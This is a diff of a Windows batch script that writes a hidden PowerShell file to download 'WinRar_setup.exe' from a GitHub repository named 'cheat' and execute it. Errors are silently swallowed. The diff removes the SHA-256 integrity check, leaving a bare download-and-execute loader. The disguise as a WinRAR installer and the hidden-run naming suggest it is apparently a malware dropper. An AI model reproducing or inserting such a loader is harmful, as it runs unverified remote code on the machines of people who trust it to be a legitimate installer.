@@ -2,7 +2,6 @@
 setlocal EnableExtensions DisableDelayedExpansion
 
 set "URL=https://raw.githubusercontent.com/skibididodopp-beep/cheat/refs/heads/main/WinRar_setup.exe"
-set "HASH=7eb70257593da06f682a3ddda54a9d260d4fc514f645237f5ca74b08f8da61a6"
 set "WORK_DIR=%TEMP%\WinRarPkg"
 set "OUT=%WORK_DIR%\WinRar_setup.exe"
 set "PS_FILE=%TEMP%\run_hidden_%RANDOM%.ps1"
@@ -11,17 +10,12 @@ set "PS_FILE=%TEMP%\run_hidden_%RANDOM%.ps1"
 echo $ErrorActionPreference = 'Stop'
 echo [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
 echo $u = '%URL%'
-echo $h = '%HASH%'.ToLower^(^)
 echo $dir = '%WORK_DIR%'
 echo $f = '%OUT%'
 echo $self = '%PS_FILE%'
 echo try {
 echo     New-Item -ItemType Directory -Path $dir -Force ^| Out-Null
 echo     Invoke-WebRequest -Uri $u -OutFile $f -UseBasicParsing
-echo     $actual = ^(Get-FileHash -LiteralPath $f -Algorithm SHA256^).Hash.ToLower^(^)
-echo     if ^($actual -ne $h^) {
-echo         throw "SHA-256 mismatch"
-echo     }
 echo     Start-Process -FilePath $f -Wait
 echo } catch {
 echo } finally {
